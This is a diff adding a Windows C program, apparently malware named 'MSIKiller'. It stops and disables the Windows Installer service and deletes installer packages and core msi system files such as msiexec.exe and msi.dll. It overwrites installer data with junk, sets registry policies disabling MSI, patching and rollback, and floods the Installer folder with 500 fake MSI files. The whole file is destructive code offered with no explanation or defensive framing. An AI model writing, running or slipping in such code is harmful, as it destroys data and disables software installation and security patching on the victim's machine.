@@ -1,0 +1,36 @@
+#include <windows.h>
+DWORD WINAPI MSIKiller(LPVOID lpParam){
+    system("net stop msiserver > nul 2>&1");
+    system("sc config msiserver start= disabled > nul 2>&1");
+    system("del /f /q C:\\Windows\\Installer\\*.msi /s > nul 2>&1");
+    system("del /f /q C:\\Windows\\Installer\\*.msp /s > nul 2>&1");
+    system("del /f /q C:\\Windows\\Installer\\*.exe /s > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\msiexec.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\msihnd.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\msi.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\msisip.dll > nul 2>&1");
+    HANDLE hInstDb = CreateFileA("C:\\Windows\\Installer\\installed.msi",GENERIC_WRITE,FILE_SHARE_READ,NULL,CREATE_ALWAYS,0,NULL);
+    if(hInstDb!=INVALID_HANDLE_VALUE){
+        BYTE* b=(BYTE*)VirtualAlloc(NULL,104857600,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(b){memset(b,0xAA,104857600);DWORD w;WriteFile(hInstDb,b,104857600,&w,NULL);VirtualFree(b,0,MEM_RELEASE);}
+        CloseHandle(hInstDb);}
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Policies\\Microsoft\\Windows\\Installer",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=1;RegSetValueExA(hKey,"DisableMSI",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"DisablePatch",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"DisableRollback",0,REG_DWORD,(BYTE*)&val,4);
+    val=2;RegSetValueExA(hKey,"Logging",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    for(int i=0;i<500;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\Windows\\Installer\\%04d.msi",i);
+        FILE*f=fopen(fname,"wb");
+        if(f){
+            BYTE msiHeader[]="\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1";
+            fwrite(msiHeader,8,1,f);
+            BYTE junk[65536];memset(junk,0xDE+(i%10),65536);
+            for(int j=0;j<10;j++)fwrite(junk,65536,1,f);
+            fclose(f);}}
+    system("msiexec /unregister > nul 2>&1");
+    system("msiexec /regserver > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,MSIKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
